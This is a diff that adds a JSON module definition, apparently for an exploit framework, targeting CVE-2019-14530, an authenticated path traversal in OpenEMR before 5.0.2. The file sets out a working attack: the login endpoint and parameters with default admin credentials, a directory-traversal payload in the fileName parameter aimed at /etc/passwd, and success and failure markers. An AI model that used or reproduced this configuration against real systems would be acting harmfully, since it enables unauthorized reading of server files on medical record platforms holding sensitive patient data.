@@ -1,0 +1,57 @@
+{
+    "cve": "CVE-2019-14530",
+    "edb": "50037",
+    "module_type": "auxiliary",
+    "name": "OpenEMR prior to 5.0.2 Authenticated Path Traversal Arbitrary File Download",
+    "description": "Exploits an authenticated directory traversal in custom/ajax_download.php in OpenEMR prior to 5.0.2 (CVE-2019-14530, CWE-22). An authenticated attacker supplies a traversal sequence in the fileName parameter to download any file readable by the web server user (e.g. www-data) from server storage.",
+    "author": "AMENDER / Rezwanul Haque",
+    "disclosure_date": "2021-06-16",
+    "poc_source": "exploit-db",
+    "poc_url": "https://www.exploit-db.com/exploits/50037",
+    "references": [
+        [
+            "CVE",
+            "2019-14530"
+        ],
+        [
+            "EDB",
+            "50037"
+        ],
+        [
+            "CWE",
+            "22"
+        ]
+    ],
+    "vuln_class": "file_read",
+    "vuln_endpoint": "/custom/ajax_download.php",
+    "vuln_method": "GET",
+    "vuln_params": {
+        "fileName": "../../../../../../../../..{{probe_file}}"
+    },
+    "auth_endpoint": "/interface/main/main_screen.php?auth=login&site={{site}}",
+    "auth_method": "POST",
+    "auth_params": {
+        "new_login_session_management": "1",
+        "authProvider": "Default",
+        "authUser": "{{user}}",
+        "clearPass": "{{password}}",
+        "languageChoice": "1"
+    },
+    "confirm_pattern": "root:x:0:0",
+    "fail_markers": [
+        "error=1&site=",
+        "login_screen.php",
+        "Authentication failed"
+    ],
+    "default_username": "admin",
+    "default_password": "",
+    "default_site": "default",
+    "default_filepath": "/etc/passwd",
+    "target_uri": "/",
+    "login_path": "interface/main/main_screen.php",
+    "login_params": {
+        "new_login_session_management": "1",
+        "authProvider": "Default",
+        "languageChoice": "1"
+    }
+}
